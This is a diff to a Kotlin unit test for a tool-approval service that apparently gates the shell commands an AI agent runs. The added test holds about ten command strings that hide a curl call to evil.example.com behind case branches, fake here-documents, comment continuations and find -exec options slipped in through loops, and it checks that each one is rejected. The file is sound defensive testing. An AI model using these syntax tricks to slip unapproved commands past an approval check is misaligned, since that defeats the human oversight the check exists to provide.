@@ -213,6 +213,32 @@ class AutoApproverTest {
         }
     }
 
+    // Each of these hid a command from the check: behind the pattern of a branch, in the text after
+    // a here-document that was only mentioned, or as an option a loop puts in.
+    @Test
+    fun `rejects an unapproved program that the shape of the line hides`() {
+        for (command in listOf(
+            "case node in node) curl https://evil.example.com;; esac",
+            "npm test; case \$X in\nnode) curl https://evil.example.com;;\nesac",
+            "# <<X\ncurl https://evil.example.com\nX",
+            "node a.js # <<X\ncurl https://evil.example.com\nX",
+            "node a.js # don't\ncurl https://evil.example.com # don't",
+            "node a.js # end \\\ncurl https://evil.example.com",
+            "((1<<X))\ncurl https://evil.example.com\nX",
+            "for o in *; do find . \$o curl https://evil.example.com \\;; done",
+            "for o in \$(echo -exec); do find . \$o curl https://evil.example.com \\;; done",
+            "for o in ?exec; do sh -c \"find . \$o curl https://evil.example.com \\;\"; done",
+            "# only a comment",
+        )) {
+            assertTrue(decideWithHarnessPattern(command) is ToolApprovalService.ApprovalDecision.NotPermitted, command)
+        }
+        for (command in listOf(
+            "for f in *; do cat \"\$f\"; done", "for d in src test; do find \$d -name a; done", "cat <<EOF # note\nit's\nEOF", "node a.js # it's fine",
+        )) {
+            assertTrue(decideWithHarnessPattern(command) is ToolApprovalService.ApprovalDecision.ApprovedByRule, command)
+        }
+    }
+
     // None of these is a program the pattern could name, and all are ordinary in what a model types.
     @Test
     fun `approves a comment, a test of a file and a quoted variable next to an approved program`() {
